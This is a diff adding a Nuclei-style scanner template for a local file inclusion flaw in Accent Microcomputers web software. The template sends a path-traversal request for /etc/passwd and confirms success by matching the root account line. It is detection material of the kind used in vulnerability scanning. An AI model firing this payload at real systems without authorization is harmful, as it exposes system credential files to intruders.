@@ -1,0 +1,32 @@
+id: accent-microcomputers-lfi
+name: Accent Microcomputers LFI
+author: 0x_Akoko
+severity: high
+description: A local file inclusion vulnerability in Accent Microcomputers offerings could allow remote attackers to retrieve password files.
+tags:
+- microcomputers
+- accent
+- lfi
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2018050036
+- http://www.accent.com.pl
+info:
+  cwe-id: CWE-23
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?id=50&file=../../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: status
+    status:
+    - 200
